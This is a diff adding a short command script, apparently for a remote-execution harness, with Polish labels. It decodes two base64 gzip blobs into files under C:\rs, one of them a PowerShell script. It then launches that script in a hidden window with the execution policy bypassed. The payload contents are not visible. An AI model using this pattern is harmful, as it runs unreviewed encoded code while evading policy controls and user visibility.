@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zm.txt') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICH4lOGsCA3ptLnR4dACV0EsKgzAYBOC9p5gDZBH946vbolAK9gxaQwnUJGhEzenb0kUfbhRmO8PH+E7VemHQdV97hAfYxdUaKSUpQyM9TGvNpGTrFWLB4OHkzcC+os2kl+7dUCNa0/RegjhDRCmhG56ruKvBSaBUd1kZV5pRt8V8ldYpo5FxnnLOI8yxCPwPRXxRaEURtIWSMyThToigP0j2gcTrTyjfAolChnjvJZQH50t1Ko7BA9tpLRelAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zm.txt'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zm.txt').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-skan2.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICHMmOGsCA3RtcC51UGZFYmZEYW1vAHWQwUrDQBCG73mKISymQjdawUtKBWkVgmClFuwhKNvNNElNdkN20ppWn8yDj+QruKk9WMXTLsP/f/8/8/n+IWMYBlFlnFFmCl0r4vbzHBYiQeC7505QCqNWw897Z/4qjeEVxjXx2zrP+zDBQq+Qh4TFLxW/1pXEPrh5RlgJmMFGLJFEAKwzRUN8R54F0bHrMFSrYBgOvJ7nLGolKdMKph0277JFlyXHW7BF3V3TiM3dw1jPzu8qnVSiGAkS0QSTOheE8X0pJEKbFUmtFlniL41W3r4Z8KtLOP2LsitQaym/kY3VT1DWlcFfRncwGACbA1sAS2wnVb5AmYtmXWVJStBCgMsfI3+dqVivjb9vQ6b18sTa4eziqGcP+5BihXw8X6Ik2AJ7Aq40FYJkCt5jEHjwBm/OFMoM5S7BnOyhJ0YK5ZsSZcv1fO8fVWPsolzHctPQgdy9Gd+GV0PX+QKBrHNmFwIAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-skan2.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-skan2.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-skan2.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-skan2.ps1 > C:\rs\out-skan2.txt 2>&1'; 'ruszylo'
+XX
